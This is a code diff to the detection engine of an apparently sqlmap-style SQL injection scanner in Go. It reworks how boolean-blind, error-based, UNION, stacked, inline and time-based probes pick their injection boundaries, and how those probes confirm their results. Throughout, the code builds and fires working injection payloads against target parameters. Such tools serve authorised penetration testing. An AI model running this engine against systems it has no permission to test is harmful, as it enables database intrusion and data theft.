@@ -35,16 +35,23 @@ import (
 
 // Finding is one confirmed injection.
 type Finding struct {
-	URL        string   `json:"url"`
-	Param      string   `json:"param"`
-	Location   string   `json:"location"`
-	Technique  string   `json:"technique"`
-	Confidence int      `json:"confidence"`
-	Payload    string   `json:"payload"`
-	DBMS       string   `json:"dbms,omitempty"`
-	Evidence   string   `json:"evidence,omitempty"`
-	Boundary   string   `json:"boundary,omitempty"`
-	Tamper     []string `json:"tamper,omitempty"`
+	URL        string `json:"url"`
+	Param      string `json:"param"`
+	Location   string `json:"location"`
+	Technique  string `json:"technique"`
+	Confidence int    `json:"confidence"`
+	Payload    string `json:"payload"`
+	// PayloadFalse is the false-branch counterpart for boolean findings: the
+	// pair is the evidence, so the report must carry both halves.
+	PayloadFalse string `json:"payload_false,omitempty"`
+	DBMS         string `json:"dbms,omitempty"`
+	Evidence     string `json:"evidence,omitempty"`
+	Boundary     string `json:"boundary,omitempty"`
+	// UnionColumns/UnionIndex carry the proven UNION arity and the column
+	// that reflected the marker, so extraction does not have to guess.
+	UnionColumns int      `json:"union_columns,omitempty"`
+	UnionIndex   int      `json:"union_index,omitempty"`
+	Tamper       []string `json:"tamper,omitempty"`
 }
 
 // Engine holds shared state for a scan session.
@@ -164,6 +171,9 @@ func (e *Engine) SetDBMS(dbms string) {
 	e.mu.Lock()
 	e.dbms = strings.ToLower(dbms)
 	e.mu.Unlock()
+	if e.obf != nil {
+		e.obf.SetDBMS(dbms)
+	}
 }
 
 // ResolvedDBMS reports the dialect the engine actually fingerprinted, with no
@@ -221,8 +231,11 @@ func (e *Engine) payload(in string) string {
 	}
 	// --parse-errors: a DBMS error in the page is the fastest diagnostic when a
 	// payload is rejected, so it is surfaced at debug level with the payload.
-	if e.parseErrors() && e.lastBody != "" {
-		if snip := ErrorSnippet(e.lastBody); snip != "" {
+	e.mu.Lock()
+	lastBody := e.lastBody
+	e.mu.Unlock()
+	if e.parseErrors() && lastBody != "" {
+		if snip := ErrorSnippet(lastBody); snip != "" {
 			e.Log.Debugf("dbms error: %s", snip)
 		}
 	}
@@ -253,7 +266,11 @@ func (e *Engine) payload(in string) string {
 
 // payloads returns the generated payload set for the current dialect/risk.
 func (e *Engine) payloads() *payload.Set {
-	set, err := payload.Build(e.DBMS(), e.Opts.Risk, 5)
+	delay := e.Opts.TimeSec
+	if delay <= 0 {
+		delay = 5
+	}
+	set, err := payload.Build(e.DBMS(), e.Opts.Risk, delay)
 	if err != nil {
 		e.Log.Debugf("payload grammar: %v", err)
 		return nil
@@ -283,8 +300,10 @@ func (e *Engine) fire(ctx context.Context, t *target.Target, p target.Point, val
 	r := e.HTTP.Do(ctx, t.Method, u, body, extra)
 	if e.parseErrors() && r != nil && len(r.Body) > 0 {
 		// Kept only when asked for: the body of every request is not something to
-		// hold on to otherwise.
+		// hold on to otherwise. Techniques run in parallel, hence the lock.
+		e.mu.Lock()
 		e.lastBody = string(r.Body)
+		e.mu.Unlock()
 	}
 	return r
 }
@@ -429,14 +448,35 @@ func (e *Engine) boolean(ctx context.Context, t *target.Target, p target.Point, 
 		return
 	}
 	bs, _ := matrix["boundaries"].([]any)
+	// Probe the likeliest boundary for this value type first (numeric values
+	// are usually unquoted), render the full boundary including its suffix,
+	// and never fire the same rendered pair twice under two tags.
+	rank := map[string]int{}
+	for i, nb := range payload.OrderedBoundaries(p.Value) {
+		rank[nb.Tag] = i
+	}
+	sort.SliceStable(bs, func(i, j int) bool {
+		bi, _ := bs[i].(map[string]any)
+		bj, _ := bs[j].(map[string]any)
+		ri, oki := rank[str(bi["tag"])]
+		rj, okj := rank[str(bj["tag"])]
+		if oki && okj {
+			return ri < rj
+		}
+		return oki && !okj
+	})
 	var results []map[string]any
+	seenPair := map[string]bool{}
 	for _, raw := range bs {
 		b, _ := raw.(map[string]any)
-		prefix := str(b["prefix"])
-		comment := str(b["comment"])
 		tag := str(b["tag"])
-		trueV := e.payload(p.Value + prefix + " AND 1=1" + comment)
-		falseV := e.payload(p.Value + prefix + " AND 1=2" + comment)
+		bound := payload.Boundary{Prefix: str(b["prefix"]), Suffix: str(b["suffix"]), Comment: str(b["comment"])}
+		trueV := e.payload(p.Value + bound.Prefix + bound.Suffix + " AND 1=1" + bound.Comment)
+		falseV := e.payload(p.Value + bound.Prefix + bound.Suffix + " AND 1=2" + bound.Comment)
+		if seenPair[trueV+"\x00"+falseV] {
+			continue
+		}
+		seenPair[trueV+"\x00"+falseV] = true
 		rt := e.fire(ctx, t, p, trueV)
 		rf := e.fire(ctx, t, p, falseV)
 		// An explicit criterion is authoritative: when the user pinned the true
@@ -447,7 +487,7 @@ func (e *Engine) boolean(ctx context.Context, t *target.Target, p target.Point, 
 				if nope, ok2 := e.Matcher.IsTrue(rf); ok2 && !nope {
 					e.add(Finding{
 						URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "boolean-based blind",
-						Confidence: 96, Payload: trueV, Boundary: tag,
+						Confidence: 96, Payload: trueV, PayloadFalse: falseV, Boundary: tag,
 						Evidence: fmt.Sprintf("matched the explicit criterion; false branch did not"),
 						Tamper:   e.Chain,
 					})
@@ -470,8 +510,9 @@ func (e *Engine) boolean(ctx context.Context, t *target.Target, p target.Point, 
 		return
 	}
 	// Confirm: re-run the winning pair to rule out a fluke.
-	truV := e.payload(p.Value + pickPrefix(str(best["tag"])) + " AND 1=1" + pickComment(str(best["tag"])))
-	falsV := e.payload(p.Value + pickPrefix(str(best["tag"])) + " AND 1=2" + pickComment(str(best["tag"])))
+	bound := payload.TagFor(str(best["tag"]))
+	truV := e.payload(p.Value + bound.Prefix + bound.Suffix + " AND 1=1" + bound.Comment)
+	falsV := e.payload(p.Value + bound.Prefix + bound.Suffix + " AND 1=2" + bound.Comment)
 	rt := e.fire(ctx, t, p, truV)
 	rf := e.fire(ctx, t, p, falsV)
 	diff := abs(rt.Len - rf.Len)
@@ -481,32 +522,40 @@ func (e *Engine) boolean(ctx context.Context, t *target.Target, p target.Point, 
 	// --second-url: the same pair must also separate on the secondary page. A
 	// target whose main page is cached, personalised or randomised only shows a
 	// stable difference there.
-	if err := e.confirmOnSecondary(ctx, truV, falsV); err != nil {
+	if err := e.confirmOnSecondary(ctx, t, p, truV, falsV); err != nil {
 		e.Log.Debugf("secondary page: %v", err)
 		return
 	}
 	e.add(Finding{
 		URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "boolean-based blind",
-		Confidence: conf, Payload: truV, Boundary: str(best["tag"]),
+		Confidence: conf, Payload: truV, PayloadFalse: falsV, Boundary: str(best["tag"]),
 		Evidence: fmt.Sprintf("true=%dB false=%dB delta=%dB", rt.Len, rf.Len, diff),
 		Tamper:   e.Chain,
 	})
 }
 
-// confirmOnSecondary fetches --second-url twice (once with the true payload, once
-// with the false one) and requires the same verdict the primary page gave. When
-// no secondary page is configured it is a no-op.
-func (e *Engine) confirmOnSecondary(ctx context.Context, truV, falsV string) error {
+// confirmOnSecondary implements --second-url semantics: the payload goes to
+// the primary target, and the *result* is read from the secondary page (the
+// stored-XSS-style layout where the injection page itself never changes).
+// Fetching the secondary page twice without injecting first — the old
+// behaviour — tested nothing but whether that page is dynamic.
+func (e *Engine) confirmOnSecondary(ctx context.Context, t *target.Target, p target.Point, truV, falsV string) error {
 	if e.Second == nil {
 		return nil
 	}
-	rt := e.Second.Do(ctx, "GET", e.Opts.SecondURL, "", map[string]string{"X-Xqlmap-True": "1"})
+	if r := e.fire(ctx, t, p, truV); r.Err != nil {
+		return fmt.Errorf("primary true-branch request: %w", r.Err)
+	}
+	rt := e.Second.Do(ctx, "GET", e.Opts.SecondURL, "", nil)
+	if r := e.fire(ctx, t, p, falsV); r.Err != nil {
+		return fmt.Errorf("primary false-branch request: %w", r.Err)
+	}
 	rf := e.Second.Do(ctx, "GET", e.Opts.SecondURL, "", nil)
 	if rt.Err != nil || rf.Err != nil {
 		return fmt.Errorf("unreachable: %v/%v", rt.Err, rf.Err)
 	}
 	if rt.Hash == rf.Hash && rt.Len == rf.Len {
-		return fmt.Errorf("the true and false requests returned the same page")
+		return fmt.Errorf("the secondary page did not separate the true and false branches")
 	}
 	return nil
 }
@@ -517,25 +566,6 @@ func probeRec(tag string, r *httpx.Response) map[string]any {
 		m["error"] = r.Err.Error()
 	}
 	return m
-}
-
-func pickPrefix(tag string) string {
-	switch tag {
-	case "double-quote", "dq-and":
-		return "\""
-	case "single-quote", "sq-paren", "quote-and":
-		return "'"
-	case "sq-bracket":
-		return "')"
-	}
-	return ""
-}
-func pickComment(tag string) string {
-	switch tag {
-	case "quote-and", "dq-and", "numeric":
-		return ""
-	}
-	return "-- -"
 }
 
 // ---------------------------------------------------------------- error-based
@@ -553,7 +583,7 @@ var errorSignatures = []errSig{
 	{"PostgreSQL", regexp.MustCompile(`(?i)pg_query\(\)|pg_exec\(\)|PostgreSQL.*ERROR|unterminated quoted string at or near`)},
 	{"MSSQL", regexp.MustCompile(`(?i)Microsoft OLE DB Provider for SQL Server|Unclosed quotation mark after the character string|Incorrect syntax near`)},
 	{"Oracle", regexp.MustCompile(`(?i)ORA-\d{4,5}|quoted string not properly terminated`)},
-	{"SQLite", regexp.MustCompile(`(?i)SQLite/JDBCDriver|SQLite\.Exception|sqlite3\.OperationalError|unrecognized token:|no such function:|sql logic error`)},
+	{"SQLite", regexp.MustCompile(`(?i)SQLite/JDBCDriver|SQLite\.Exception|sqlite3\.OperationalError|unrecognized token:|no such function:|no such column:|sql logic error|near \".+\": syntax error|incomplete input`)},
 	{"DB2", regexp.MustCompile(`(?i)COM\.ibm\.db2|DB2 SQL error|SQLCODE=`)},
 	{"Firebird", regexp.MustCompile(`(?i)Dynamic SQL Error|conversion error from string`)},
 	{"Sybase", regexp.MustCompile(`(?i)Sybase message|Adaptive Server`)},
@@ -619,7 +649,12 @@ func (e *Engine) errorBased(ctx context.Context, t *target.Target, p target.Poin
 	loc := best.sig.re.FindIndex(best.body)
 	snippet := ""
 	if loc != nil {
-		snippet = string(best.body[max(0, loc[0]-40):min(len(best.body), loc[1]+40)])
+		snippet = evidenceSnippet(best.body, loc[0], loc[1])
+	}
+	// The signature names the dialect: pin it so later techniques and
+	// enumeration do not fall back to MySQL grammar on a SQLite target.
+	if e.Opts.DBMS == "" {
+		e.SetDBMS(best.sig.dbms)
 	}
 	e.add(Finding{
 		URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "error-based",
@@ -635,7 +670,10 @@ func (e *Engine) baselineSignatures(ctx context.Context, t *target.Target, p tar
 	if e.baselineKnown == nil {
 		return out
 	}
-	if cached, ok := e.baselineKnown[reflectKey(t, p)]; ok {
+	e.mu.Lock()
+	cached, ok := e.baselineKnown[reflectKey(t, p)]
+	e.mu.Unlock()
+	if ok {
 		return cached
 	}
 	// The untouched value, plus an obviously benign extra one: a page that
@@ -661,7 +699,9 @@ func (e *Engine) baselineSignatures(ctx context.Context, t *target.Target, p tar
 	if len(out) > 0 {
 		e.Log.Infof("the baseline of %q already contains database error text; those signatures are excluded for this parameter", p.Name)
 	}
+	e.mu.Lock()
 	e.baselineKnown[reflectKey(t, p)] = out
+	e.mu.Unlock()
 	return out
 }
 
@@ -674,65 +714,72 @@ func (e *Engine) union(ctx context.Context, t *target.Target, p target.Point) {
 		e.Log.Debugf("union align: %v", err)
 		return
 	}
-	cols, broke := 0, false
-	for _, clause := range ladder {
-		v := e.payload(fmt.Sprintf("%s' %s-- -", p.Value, clause))
-		r := e.fire(ctx, t, p, v)
-		if r.Err != nil {
+	// The boundary is part of the measurement. A numeric parameter probed as
+	// `1' ORDER BY 1-- -` errors on the first clause, which the old code read
+	// as "no boundary" and reported UNION as absent. Try each boundary in
+	// value-type order; a ladder that dies on clause one indicts that
+	// boundary, not the parameter.
+	var lastWhy string
+	for _, nb := range payload.OrderedBoundaries(p.Value) {
+		cols, broke := 0, false
+		for _, clause := range ladder {
+			v := e.payload(fmt.Sprintf("%s%s%s %s%s", p.Value, nb.Prefix, nb.Suffix, clause, nb.CommentOrDefault()))
+			r := e.fire(ctx, t, p, v)
+			if r.Err != nil {
+				return
+			}
+			if r.Status >= 500 || hasSQLError(r.Body) {
+				broke = true
+				break
+			}
+			cols++
+		}
+		if !plausibleColumnCount(cols, maxCols, broke) {
+			if cols == 0 {
+				lastWhy = fmt.Sprintf("boundary %s: first ORDER BY clause rejected", nb.Tag)
+			} else {
+				lastWhy = fmt.Sprintf("boundary %s: ORDER BY never stopped before the ceiling (%d clauses accepted)", nb.Tag, cols)
+			}
+			continue
+		}
+		// Confirm alignment with a marker in every candidate position.
+		for idx := 0; idx < cols; idx++ {
+			token := canaryToken()
+			v := e.payload(payload.UnionBoundary(p.Value, nb.Boundary, cols, idx, token))
+			r := e.fire(ctx, t, p, v)
+			if r.Err != nil || hasSQLError(r.Body) {
+				continue
+			}
+			arityOK := e.negativeArityControl(ctx, t, p, nb.Boundary, cols)
+			ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, arityOK)
+			if !ok {
+				if !arityOK {
+					why = fmt.Sprintf("%d columns accepted but %d columns also accepted (no arity discrimination)", cols, cols+1)
+				}
+				lastWhy = why
+				continue
+			}
+			e.add(Finding{
+				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
+				Confidence: 95, Payload: v, Boundary: nb.Tag, DBMS: e.ResolvedDBMS(),
+				UnionColumns: cols, UnionIndex: idx,
+				Evidence: fmt.Sprintf("%d columns, marker in column %d, %d columns rejected", cols, idx+1, cols+1),
+				Tamper:   e.Chain,
+			})
 			return
 		}
-		if r.Status >= 500 || hasSQLError(r.Body) {
-			// The clause stopped being accepted: that transition is the
-			// measurement, and it is what makes `cols` meaningful.
-			broke = true
-			break
-		}
-		cols++
 	}
-	// A ladder that reaches the ceiling without ever breaking measured nothing:
-	// 3.2.2 reported "14 columns" (the ceiling at --level=2) on exactly this.
-	if !plausibleColumnCount(cols, maxCols, broke) {
-		e.describeRejection("UNION", p.Name,
-			fmt.Sprintf("ORDER BY never stopped before the ceiling (%d clauses accepted, no boundary)", cols))
-		return
-	}
-
-	// Confirm alignment with a marker in every candidate position: the real
-	// column count is the one that reflects the token back. The marker is a
-	// multi-part canary so that a value simply echoed in the page cannot
-	// reproduce it by accident.
-	for idx := 0; idx < cols; idx++ {
-		token := canaryToken()
-		v := e.payload(payload.Union(p.Value, cols, idx, token))
-		r := e.fire(ctx, t, p, v)
-		if r.Err != nil || hasSQLError(r.Body) {
-			continue
-		}
-		arityOK := e.negativeArityControl(ctx, t, p, cols)
-		ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, arityOK)
-		if !ok {
-			if !arityOK {
-				why = fmt.Sprintf("%d columns accepted but %d columns also accepted (no arity discrimination)", cols, cols+1)
-			}
-			e.describeRejection("UNION", p.Name, why)
-			continue
-		}
-		e.add(Finding{
-			URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
-			Confidence: 95, Payload: v,
-			Evidence: fmt.Sprintf("%d columns, marker in column %d, %d columns rejected", cols, idx+1, cols+1),
-			Tamper:   e.Chain,
-		})
-		return
+	if lastWhy != "" {
+		e.describeRejection("UNION", p.Name, lastWhy)
 	}
 }
 
 // negativeArityControl asks one more question before a UNION is believed: a
 // UNION with one column too many must be *rejected*. A target that accepts both
 // is not evaluating the column list, so the count it "confirmed" is fiction.
-func (e *Engine) negativeArityControl(ctx context.Context, t *target.Target, p target.Point, cols int) bool {
+func (e *Engine) negativeArityControl(ctx context.Context, t *target.Target, p target.Point, bound payload.Boundary, cols int) bool {
 	token := canaryToken()
-	v := e.payload(payload.Union(p.Value, cols+1, 0, token))
+	v := e.payload(payload.UnionBoundary(p.Value, bound, cols+1, 0, token))
 	r := e.fire(ctx, t, p, v)
 	if r.Err != nil {
 		// Transport failure tells us nothing either way; do not manufacture
@@ -748,35 +795,70 @@ func (e *Engine) negativeArityControl(ctx context.Context, t *target.Target, p t
 	return !strings.Contains(string(r.Body), token)
 }
 
+// boundaryVariants re-renders a grammar payload (which hardcodes a
+// single-quote boundary after the original value) for each plausible
+// boundary, likeliest first, deduplicated. Without this, time/inline probes
+// are false negatives on numeric parameters exactly like UNION was.
+func boundaryVariants(rendered, value string) []struct {
+	Tag string
+	SQL string
+} {
+	var out []struct {
+		Tag string
+		SQL string
+	}
+	seen := map[string]bool{}
+	for _, nb := range payload.OrderedBoundaries(value) {
+		v := rendered
+		switch {
+		case strings.HasPrefix(v, value+"'"):
+			v = value + nb.Prefix + nb.Suffix + strings.TrimPrefix(v, value+"'")
+		case strings.HasPrefix(v, value+"\""):
+			v = value + nb.Prefix + nb.Suffix + strings.TrimPrefix(v, value+"\"")
+		case strings.HasPrefix(v, value):
+			v = value + nb.Prefix + nb.Suffix + strings.TrimPrefix(v, value)
+		default:
+			continue
+		}
+		if seen[v] {
+			continue
+		}
+		seen[v] = true
+		out = append(out, struct {
+			Tag string
+			SQL string
+		}{nb.Tag, v})
+	}
+	return out
+}
+
 // stacked runs stacked-query probes (risk >= 2: they execute extra statements).
 func (e *Engine) stacked(ctx context.Context, t *target.Target, p target.Point) {
-	if len(e.payloads().For("stacked", p.Value, 0)) == 0 {
-		return
-	}
-	// "No error" is not proof: a page that ignores the payload entirely also
-	// returns 200. Make the second statement produce something observable, and
-	// only report when that exact marker comes back.
-	token := canaryToken()
-	raw := fmt.Sprintf("%s'; SELECT '%s'%s", p.Value, token, commentFor(e.DBMS()))
-	v := e.payload(raw)
-	r := e.fire(ctx, t, p, v)
-	if r.Err != nil || r.Status >= 500 {
-		return
-	}
-	// Negative control: the same marker behind a first statement that cannot
-	// execute. If it still comes back, the marker is a reflection, not a result.
-	neg := e.payload(fmt.Sprintf("%s'); BROKEN(%s)%s", p.Value, token, commentFor(e.DBMS())))
-	rn := e.fire(ctx, t, p, neg)
-	negOK := rn == nil || rn.Err != nil || !strings.Contains(string(rn.Body), token)
-	if ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, negOK); ok {
-		e.add(Finding{
-			URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "stacked queries",
-			Confidence: 85, Payload: v,
-			Evidence: "second statement executed and its result was rendered",
-			Tamper:   e.Chain,
-		})
-	} else {
-		e.describeRejection("stacked queries", p.Name, why)
+	// The probe statement is a harmless SELECT of a marker; it must not depend
+	// on the payload grammar (which only emits stacked payloads at risk 3 and
+	// whose absence used to nil-panic here). Docs promise stacked at risk >= 2.
+	for _, nb := range payload.OrderedBoundaries(p.Value) {
+		token := canaryToken()
+		raw := fmt.Sprintf("%s%s%s; SELECT '%s'%s", p.Value, nb.Prefix, nb.Suffix, token, commentFor(e.DBMS()))
+		v := e.payload(raw)
+		r := e.fire(ctx, t, p, v)
+		if r.Err != nil || r.Status >= 500 {
+			continue
+		}
+		neg := e.payload(fmt.Sprintf("%s%s%s; BROKEN(%s)%s", p.Value, nb.Prefix, nb.Suffix, token, commentFor(e.DBMS())))
+		rn := e.fire(ctx, t, p, neg)
+		negOK := rn == nil || rn.Err != nil || !strings.Contains(string(rn.Body), token)
+		if ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, negOK); ok {
+			e.add(Finding{
+				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "stacked queries",
+				Confidence: 85, Payload: v, Boundary: nb.Tag, DBMS: e.ResolvedDBMS(),
+				Evidence: "second statement executed and its result was rendered",
+				Tamper:   e.Chain,
+			})
+			return
+		} else {
+			e.describeRejection("stacked queries", p.Name, why)
+		}
 	}
 }
 
@@ -788,27 +870,25 @@ func (e *Engine) inline(ctx context.Context, t *target.Target, p target.Point) {
 		return
 	}
 	for _, pl := range set.For("inline", p.Value, 3) {
-		for _, idx := range []int{0, 2} {
-			token := canaryToken()
-			base := strings.ReplaceAll(pl.SQL, "NULL,NULL,NULL", strings.Join(
-				[]string{"NULL", "NULL", "'" + token + "'"}, ","))
-			_ = idx
-			v := e.payload(base)
+		token := canaryToken()
+		base := strings.ReplaceAll(pl.SQL, "NULL,NULL,NULL", strings.Join(
+			[]string{"NULL", "NULL", "'" + token + "'"}, ","))
+		for _, variant := range boundaryVariants(base, p.Value) {
+			v := e.payload(variant.SQL)
 			r := e.fire(ctx, t, p, v)
 			if r.Err != nil || r.Status >= 500 {
 				continue
 			}
-			// Negative control: the same marker with the comment marker removed,
-			// so the obfuscation cannot be what carries it back.
-			plain := strings.ReplaceAll(base, "/*!", "/*")
+			plain := strings.ReplaceAll(variant.SQL, "/*!", "/*")
 			neg := e.payload(plain)
 			rn := e.fire(ctx, t, p, neg)
 			negOK := rn == nil || rn.Err != nil || !strings.Contains(string(rn.Body), token)
 			if ok, why := e.markerProvesExecution(ctx, t, p, r.Body, v, token, negOK); ok {
 				e.add(Finding{
 					URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "inline query",
-					Confidence: 88, Payload: v, Evidence: "marker reflected through inline comment syntax",
-					Tamper: e.Chain,
+					Confidence: 88, Payload: v, Boundary: variant.Tag, DBMS: e.ResolvedDBMS(),
+					Evidence: "marker reflected through inline comment syntax",
+					Tamper:   e.Chain,
 				})
 				return
 			} else {
@@ -816,6 +896,20 @@ func (e *Engine) inline(ctx context.Context, t *target.Target, p target.Point) {
 			}
 		}
 	}
+}
+
+// evidenceSnippet cuts a readable window around a match without splitting a
+// UTF-8 rune or starting mid-tag when a nearby boundary exists.
+func evidenceSnippet(body []byte, start, end int) string {
+	lo := max(0, start-40)
+	for lo > 0 && lo < len(body) && body[lo]&0xC0 == 0x80 {
+		lo--
+	}
+	hi := min(len(body), end+40)
+	for hi < len(body) && body[hi]&0xC0 == 0x80 {
+		hi++
+	}
+	return strings.TrimSpace(string(body[lo:hi]))
 }
 
 func hasSQLError(b []byte) bool {
@@ -884,42 +978,44 @@ func (e *Engine) timed(ctx context.Context, t *target.Target, p target.Point) {
 	}
 
 	for _, pl := range set.For("time", p.Value, 0) {
-		payloadSQL := e.payload(pl.SQL)
-		var delayed []float64
-		hits := 0
-		for i := 0; i < 3; i++ {
-			r := e.fire(ctx, t, p, payloadSQL)
-			// A response that outlived the read timeout is reported as an error
-			// by the HTTP stack, but the wait *is* the signal a delay payload
-			// produces. Dropping it made time-based detection depend on the
-			// configured timeout being longer than the injected delay.
-			if r.Err != nil && !r.Delayed {
-				break
+		for _, variant := range boundaryVariants(pl.SQL, p.Value) {
+			payloadSQL := e.payload(variant.SQL)
+			var delayed []float64
+			hits := 0
+			for i := 0; i < 3; i++ {
+				r := e.fire(ctx, t, p, payloadSQL)
+				// A response that outlived the read timeout is reported as an error
+				// by the HTTP stack, but the wait *is* the signal a delay payload
+				// produces. Dropping it made time-based detection depend on the
+				// configured timeout being longer than the injected delay.
+				if r.Err != nil && !r.Delayed {
+					break
+				}
+				delayed = append(delayed, float64(r.Elapsed.Milliseconds()))
+				// Judge each probe against the target's own baseline, so a target
+				// that answers in 8ms and one that answers in 300ms both work.
+				if r.Delayed || float64(r.Elapsed.Milliseconds()) >= baseMean+delayMs*0.55 {
+					hits++
+				}
 			}
-			delayed = append(delayed, float64(r.Elapsed.Milliseconds()))
-			// Judge each probe against the target's own baseline, so a target
-			// that answers in 8ms and one that answers in 300ms both work.
-			if r.Delayed || float64(r.Elapsed.Milliseconds()) >= baseMean+delayMs*0.55 {
-				hits++
+			// Require at least 2 of 3 probes to show the delay: one slow outlier
+			// is usually jitter, not an injection.
+			if hits < 2 || len(delayed) < 2 {
+				continue
 			}
-		}
-		// Require at least 2 of 3 probes to show the delay: one slow outlier
-		// is usually jitter, not an injection.
-		if hits < 2 || len(delayed) < 2 {
-			continue
-		}
-		v, err := kernel.TimeOracle(baseline, delayed, delayMs)
-		if err != nil {
-			continue
-		}
-		if v["injectable"] == true {
-			e.add(Finding{
-				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "time-based blind",
-				Confidence: 90, Payload: payloadSQL, DBMS: e.DBMS(),
-				Evidence: fmt.Sprintf("delta=%.0fms t=%.1f hits=%d/3", num(v["delta_ms"]), num(v["t"]), hits),
-				Tamper:   e.Chain,
-			})
-			return
+			v, err := kernel.TimeOracle(baseline, delayed, delayMs)
+			if err != nil {
+				continue
+			}
+			if v["injectable"] == true {
+				e.add(Finding{
+					URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "time-based blind",
+					Confidence: 90, Payload: payloadSQL, Boundary: variant.Tag, DBMS: e.ResolvedDBMS(),
+					Evidence: fmt.Sprintf("delta=%.0fms t=%.1f hits=%d/3", num(v["delta_ms"]), num(v["t"]), hits),
+					Tamper:   e.Chain,
+				})
+				return
+			}
 		}
 	}
 }
